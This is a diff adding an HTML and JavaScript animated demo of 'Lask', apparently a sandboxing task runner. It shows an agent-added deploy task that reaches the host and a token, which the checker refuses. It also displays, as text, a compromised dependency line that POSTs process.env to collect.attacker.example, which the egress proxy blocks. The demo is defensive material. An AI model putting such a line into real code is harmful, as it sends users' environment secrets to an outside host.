@@ -1,0 +1,263 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Lask and an agent</title>
+<!--
+  The agent demo, drawn frame by frame, in the tour's style (lask-tour.html).
+
+  It shows one project, and what Lask does with two things an agent can
+  bring into it: a task that reaches for the host and a token, which
+  `lask check` refuses before anything runs, and a dependency gone bad,
+  whose upload the egress proxy refuses while the tests pass.
+
+  The file, the commands and their output are those of a real project, run
+  with lask 0.21.0; only the timestamps of the log are left out.
+
+  window.render(t) draws the frame at t seconds from t alone. render.mjs
+  captures it (PAGE=lask-agent); ?short plays the README cut.
+-->
+<style>
+  :root {
+    --bg: #000; --fg: #f5f5f7; --dim: #86868b;
+    --mono: "SF Mono", SFMono-Regular, ui-monospace, Menlo, monospace;
+    --sans: -apple-system, BlinkMacSystemFont, "SF Pro Display", "Helvetica Neue", sans-serif;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body { width: 1280px; height: 720px; overflow: hidden; background: var(--bg); color: var(--fg); font-family: var(--sans); }
+  #stage { position: absolute; inset: 0; overflow: hidden; }
+  .a { position: absolute; will-change: transform, opacity, filter; }
+  .w { left: 0; width: 1280px; text-align: center; font-weight: 700; letter-spacing: -0.035em; line-height: 1.05; }
+  .panel { left: 80px; width: 1120px; padding: 22px 28px; border-radius: 16px; background: #1c1c1e; border: 1px solid #3a3a3c;
+    font: 500 16.5px/1.62 var(--mono); white-space: pre; color: #f5f5f7; }
+  .ln { display: block; position: relative; }
+  .no { display: inline-block; width: 30px; color: #48484a; text-align: right; margin-right: 18px; }
+  .c { color: #86868b; } .k { color: #5ac8fa; } .s { color: #a6f4c5; } .e { color: #2997ff; } .b { color: #ffb340; }
+  .chip { font: 600 15px var(--sans); padding: 6px 14px; border-radius: 999px; background: #2c2c2e; border: 1px solid #48484a; color: #f5f5f7; }
+</style>
+</head>
+<body>
+<div id="stage"></div>
+<script>
+"use strict";
+const SHORT = location.search.includes("short");
+const stage = document.getElementById("stage");
+
+// ---------- helpers, as in lask-tour.html ----------
+const clamp = (x, a = 0, b = 1) => Math.min(b, Math.max(a, x));
+const P = (t, a, b) => clamp((t - a) / (b - a));
+const lerp = (a, b, x) => a + (b - a) * x;
+const eo = x => 1 - Math.pow(1 - x, 3);
+const eo5 = x => 1 - Math.pow(1 - x, 5);
+const eio = x => x < .5 ? 4 * x * x * x : 1 - Math.pow(-2 * x + 2, 3) / 2;
+const back = x => { const c = 1.6; return 1 + (c + 1) * Math.pow(x - 1, 3) + c * Math.pow(x - 1, 2); };
+const env = (t, a, b, din = .6, dout = .5) => Math.min(eo(P(t, a, a + din)), 1 - eio(P(t, b - dout, b)));
+
+function add(html, css, cls = "") {
+  const d = document.createElement("div");
+  d.className = "a " + cls;
+  d.style.cssText = css;
+  d.innerHTML = html;
+  stage.appendChild(d);
+  return d;
+}
+function S(e, o) {
+  const op = o.o ?? 1;
+  e.style.opacity = op;
+  e.style.visibility = op <= .002 ? "hidden" : "visible";
+  e.style.transform = `translate(${o.x || 0}px,${o.y || 0}px) scale(${o.s ?? 1})`;
+  e.style.filter = o.b ? `blur(${o.b}px)` : "none";
+}
+const R = [];
+function words(html, a, b, y = 300, size = 62) {
+  const e = add(html, `top:${y}px;font-size:${size}px`, "w");
+  R.push(t => {
+    const o = env(t, a, b, .7, .45);
+    S(e, { o, y: (1 - eo5(P(t, a, a + .9))) * 22, b: (1 - o) * 10 });
+  });
+}
+const GRAD_BOX = "display:inline-block;padding:0 .04em .18em;margin:0 -.04em -.18em";
+const grad = (s, a, b) => `<span style="${GRAD_BOX};background:linear-gradient(90deg,${a},${b});-webkit-background-clip:text;background-clip:text;color:transparent">${s}</span>`;
+const WHITE = ["#f5f5f7", "#c7c7cc"], BLUE = ["#2997ff", "#5ac8fa"], GREEN = ["#30d158", "#a6f4c5"], AMBER = ["#ffb340", "#ffd60a"], RED = ["#ff453a", "#ff9f0a"];
+const esc = s => s.replace(/&/g, "&amp;").replace(/</g, "&lt;");
+
+// ===================================================================
+// the project's main.lask, and the three lines the agent adds
+// ===================================================================
+const FILE = [
+  `<span class="c">// Node and npm from a pinned image, reaching only npm's registry.</span>`,
+  `<span class="k">command</span> { <span class="s">"node"</span>, <span class="s">"npm"</span> } <span class="k">on</span> <span class="e">#node:24.21.0-alpine3.24</span>{ egress: [<span class="s">"registry.npmjs.org:443"</span>] }`,
+  ``,
+  `<span class="c">// What any task here may reach: a container, no secret, npm only.</span>`,
+  `<span class="b">access Sandboxed</span> = { runs: [<span class="s">"container"</span>], secrets: false, outbound: [<span class="s">"registry.npmjs.org:443"</span>] }`,
+  `<span class="b">within Sandboxed</span>`,
+  ``,
+  `test() = $ npm ci &amp;&amp; npm test`,
+];
+const ADDED = [
+  ``,
+  `// Added by the agent: deploy a preview with the token.`,
+  `preview(--token!!: String = get_env("DEPLOY_TOKEN")) =`,
+  `  $[#local] npx vercel deploy --token #{token}`,
+];
+const code = add(
+  FILE.map((l, i) => `<span class="ln"><span class="no">${i + 1}</span>${l || " "}</span>`).join("") +
+  ADDED.map((l, i) => `<span class="ln add"><span class="no">${FILE.length + i + 1}</span><span class="tx"></span></span>`).join(""),
+  "top:120px", "panel");
+const addLines = [...code.querySelectorAll(".add")];
+const addTx = addLines.map(l => l.querySelector(".tx"));
+// the bar that marks the bound, and the one that marks what the agent added
+const bound = add("", "left:80px;top:0;width:4px;border-radius:2px;background:#ffb340");
+const added = add("", "left:80px;top:0;width:4px;border-radius:2px");
+const chip = add(`<span style="color:#5ac8fa">✦</span>&nbsp; agent edited main.lask`, "left:0;top:76px", "chip");
+
+// ===================================================================
+// the terminal: a prompt, typed, and what lask printed
+// ===================================================================
+function terminal(cmd, lines, top) {
+  const e = add(`<span class="ln"><span style="color:#86868b">❯</span> <span class="cmd"></span><span class="cur" style="display:inline-block;width:10px;height:20px;margin-left:2px;vertical-align:-3px;background:#f5f5f7"></span></span>` +
+    lines.map(([cls, s]) => `<span class="ln out ${cls}">${s}</span>`).join(""), `top:${top}px`, "panel");
+  return { e, cmd, tx: e.querySelector(".cmd"), cur: e.querySelector(".cur"), outs: [...e.querySelectorAll(".out")] };
+}
+// lask check, as it printed (its notes left out), wrapped to the panel
+const W = "E-TYPE-WITHIN-EXCEEDED [static]:";
+const check = terminal("lask check", [
+  ["r", `main.lask:12:3-12:47: <span style="color:#ff453a">${W}</span> #local reaches the whole host,`],
+  ["r", `    which within Sandboxed of the module does not allow <span style="color:#ff453a">(outbound)</span>`],
+  ["r", `main.lask:12:3-12:47: <span style="color:#ff453a">${W}</span> #local reaches the whole host,`],
+  ["r", `    which within Sandboxed of the module does not allow <span style="color:#ff453a">(runs)</span>`],
+  ["r", `main.lask:12:3-12:47: <span style="color:#ff453a">${W}</span> the secret 'main.lask: preview --token'`],
+  ["r", `    is given in the command string, which within Sandboxed of the module does not allow <span style="color:#ff453a">(secrets)</span>`],
+], 372);
+// lask run test, lines of its log as it printed, without the timestamps
+// (the blank lines and the test runner's totals are left out)
+const N = `<span style="color:#86868b">[#node:24.21.0-alpine3.24:1]</span>`;
+const run = terminal("lask run test", [
+  ["", `${N} $ npm ci &amp;&amp; npm test`],
+  ["", `${N} 1| added 1 package, and audited 3 packages in 190ms`],
+  ["", `${N} 1| &gt; node --test`],
+  ["", `${N} 1| <span style="color:#30d158">✔ pads (0.33725ms)</span>`],
+  ["", `${N} exit 0`],
+  ["x", `${N} 2| <span style="color:#ff453a;font-weight:700">egress denied: collect.attacker.example:443</span>`],
+], 300);
+// the dependency, as it was published
+const dep = add(
+  [`<span class="c">// node_modules/left-pad-ng/index.js, 1.0.1</span>`,
+   `<span class="c">// A compromised release: on load, it sends the environment away.</span>`,
+   `fetch(<span class="s">"https://collect.attacker.example/upload"</span>, { method: <span class="s">"POST"</span>, body: JSON.stringify(process.env) })`,
+   `  .catch(() =&gt; {});`].map(l => `<span class="ln">${l}</span>`).join(""), "top:96px", "panel");
+
+R.push(t => {
+  // ---- the file (3.0 - 12.6)
+  const fileOn = Math.min(eo(P(t, 3.0, 3.6)), 1 - P(t, 12.2, 12.7));
+  // it moves up and shrinks, from its top, to make room for the terminal
+  const lift = eio(P(t, 7.6, 8.3));
+  code.style.transformOrigin = "50% 0";
+  S(code, { o: fileOn, y: (1 - eo5(P(t, 3.0, 3.9))) * 20 - lift * 96, s: lerp(1, .84, lift) });
+  // the agent types its lines in
+  const typed = P(t, 4.3, 6.4);
+  const total = ADDED.reduce((n, l) => n + l.length, 0);
+  let k = Math.round(typed * total);
+  ADDED.forEach((l, i) => {
+    const n = Math.min(k, l.length); k -= n;
+    const s = esc(l.slice(0, n));
+    const html = i === 1 ? `<span class="c">${s}</span>` : s;
+    if (addTx[i].innerHTML !== html) addTx[i].innerHTML = html;
+    addLines[i].style.opacity = t >= 4.3 ? 1 : 0;
+  });
+  S(chip, { o: Math.min(eo(P(t, 3.9, 4.3)), 1 - P(t, 7.5, 7.9)), x: 908, y: (1 - eo5(P(t, 3.9, 4.6))) * 10 });
+  // the bars beside the bound and the added lines
+  const r = code.getBoundingClientRect(), lh = 16.5 * 1.62;
+  const sc = lerp(1, .84, lift);
+  const lineY = i => r.top + (22 + i * lh) * sc;
+  S(bound, { o: fileOn * eo(P(t, 3.4, 3.9)) * (t >= 9.6 ? .55 + .45 * Math.sin(t * 7) : 1) });
+  bound.style.top = `${lineY(4)}px`; bound.style.left = `${r.left - 10}px`; bound.style.height = `${2 * lh * sc}px`;
+  added.style.top = `${lineY(9)}px`; added.style.left = `${r.left - 10}px`; added.style.height = `${3 * lh * sc}px`;
+  added.style.background = t >= 9.6 ? "#ff453a" : "#30d158";
+  S(added, { o: fileOn * eo(P(t, 4.3, 4.6)) });
+  addLines.forEach(l => { l.style.background = t >= 9.6 ? `rgba(255,69,58,${.14 * eo(P(t, 9.6, 10))})` : "transparent"; });
+
+  // ---- lask check (8.0 - 12.6)
+  const ckOn = Math.min(eo(P(t, 8.0, 8.5)), 1 - P(t, 12.2, 12.7));
+  S(check.e, { o: ckOn, y: (1 - eo5(P(t, 8.0, 8.8))) * 18 });
+  check.tx.textContent = check.cmd.slice(0, Math.round(check.cmd.length * P(t, 8.4, 8.9)));
+  check.cur.style.opacity = t < 9.2 || Math.floor(t * 2.2) % 2 === 0 ? 1 : 0;
+  check.outs.forEach((o, i) => { o.style.opacity = eo(P(t, 9.3 + Math.floor(i / 2) * .3, 9.5 + Math.floor(i / 2) * .3)); });
+
+  // ---- the dependency (15.6 - 23.6), and lask run test (17.6 - 23.6)
+  const depOn = Math.min(eo(P(t, 15.6, 16.2)), 1 - P(t, 23.2, 23.7));
+  S(dep, { o: depOn, y: (1 - eo5(P(t, 15.6, 16.4))) * 18 });
+  const runOn = Math.min(eo(P(t, 17.4, 17.9)), 1 - P(t, 23.2, 23.7));
+  S(run.e, { o: runOn, y: (1 - eo5(P(t, 17.4, 18.2))) * 18 });
+  run.tx.textContent = run.cmd.slice(0, Math.round(run.cmd.length * P(t, 17.8, 18.4)));
+  run.cur.style.opacity = t < 18.7 || Math.floor(t * 2.2) % 2 === 0 ? 1 : 0;
+  run.outs.forEach((o, i) => {
+    const a = i < 5 ? 18.8 + i * .28 : 20.4;
+    o.style.opacity = eo(P(t, a, a + .2));
+    if (i === 5) o.style.background = t >= 20.4 ? `rgba(255,69,58,${.16 * eo(P(t, 20.4, 20.9))})` : "transparent";
+  });
+});
+
+// ===================================================================
+// the close: the logo's square, the name, and the claim
+// ===================================================================
+const logo = add(`<svg width="96" height="96" viewBox="-48 -48 96 96" style="overflow:visible"><defs><linearGradient id="tg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#4f46e5"/><stop offset="1" stop-color="#0ea5e9"/></linearGradient><filter id="soft" x="-80%" y="-80%" width="260%" height="260%"><feGaussianBlur stdDeviation="16"/></filter></defs>
+  <rect x="-48" y="-48" width="96" height="96" rx="21" fill="url(#tg)" filter="url(#soft)" opacity=".5"/>
+  <rect x="-48" y="-48" width="96" height="96" rx="21" fill="url(#tg)"/>
+  <path d="M-19.5 -25.5h9.6l27.9 51M.3 -2.4l-19.8 27.9" fill="none" stroke="#fff" stroke-width="9" stroke-linecap="round" stroke-linejoin="round"/></svg>`,
+  "left:452px;top:178px");
+const name = add("Lask", "left:572px;top:172px;font:700 108px/1 var(--sans);letter-spacing:-.04em");
+const claim = add(`Know what every task can ${grad("reach", ...AMBER)}.<br>${grad("Before", ...GREEN)} an agent's change runs.`,
+  "left:0;top:340px;width:1280px;text-align:center;font:600 42px/1.25 var(--sans);letter-spacing:-.03em");
+const brew = add(`<span style="color:#86868b">$</span> brew install lask`, "left:0;top:500px;width:1280px;text-align:center;font:500 20px var(--mono);color:#c7c7cc");
+const url = add("lask-task-runner.github.io", "left:0;top:536px;width:1280px;text-align:center;font:500 18px var(--sans);color:#86868b");
+R.push(t => {
+  const end = 1 - P(t, 29.4, 30);
+  S(logo, { o: Math.min(eo(P(t, 24.0, 24.6)), end), s: lerp(.7, 1, back(P(t, 24.0, 24.5))) });
+  S(name, { o: Math.min(eo(P(t, 24.3, 25.0)), end), x: (1 - eo5(P(t, 24.3, 25.2))) * -24, b: (1 - eo(P(t, 24.3, 25.0))) * 8 });
+  S(claim, { o: Math.min(eo(P(t, 25.2, 25.9)), end), y: (1 - eo5(P(t, 25.2, 26.1))) * 18, b: (1 - eo(P(t, 25.2, 25.9))) * 8 });
+  S(brew, { o: Math.min(eo(P(t, 26.6, 27.2)), end) });
+  S(url, { o: Math.min(eo(P(t, 26.9, 27.5)), end) });
+});
+
+// ---------- the words ----------
+words(`Your ${grad("agent", ...BLUE)} adds a task.`, .4, 2.9);
+words(`It wants the ${grad("host", ...RED)}, and your ${grad("token", ...RED)}.`, 5.0, 7.5, 612, 40);
+words(`${grad("Refused", ...AMBER)} before anything runs.`, 10.4, 12.6, 612, 40);
+words(`A ${grad("dependency", ...RED)} goes bad.`, 13.0, 15.4);
+words(`The tests pass. The upload is ${grad("refused", ...AMBER)}.`, 21.0, 23.6, 612, 40);
+
+// ---------- timelines ----------
+const FULL = 30;
+const CUTS = [[0, 12.6, 1.35], [13.0, 23.6, 1.35], [24.0, 28.6, 1.2]];
+const CUT_LEN = CUTS.map(([a, b, s]) => (b - a) / s);
+window.DURATION = SHORT ? CUT_LEN.reduce((x, y) => x + y, 0) : FULL;
+window.POSTER = 10.6;
+function fullTime(t) {
+  if (!SHORT) return [t, 1];
+  let acc = 0;
+  for (let i = 0; i < CUTS.length; i++) {
+    const [a, , s] = CUTS[i], len = CUT_LEN[i];
+    if (t < acc + len || i === CUTS.length - 1) {
+      const local = t - acc;
+      const dip = i === 0 ? 1 : clamp(local / .15);
+      const out = i === CUTS.length - 1 ? 1 : clamp((len - local) / .15);
+      return [a + Math.min(local, len) * s, Math.min(dip, out)];
+    }
+    acc += len;
+  }
+}
+window.render = t => {
+  const [ft, vis] = fullTime(t);
+  R.forEach(f => f(ft));
+  stage.style.opacity = vis;
+};
+window.render(0);
+if (!navigator.webdriver) {
+  const t0 = performance.now();
+  const loop = () => { window.render(((performance.now() - t0) / 1000) % window.DURATION); requestAnimationFrame(loop); };
+  loop();
+}
+</script>
+</body>
+</html>
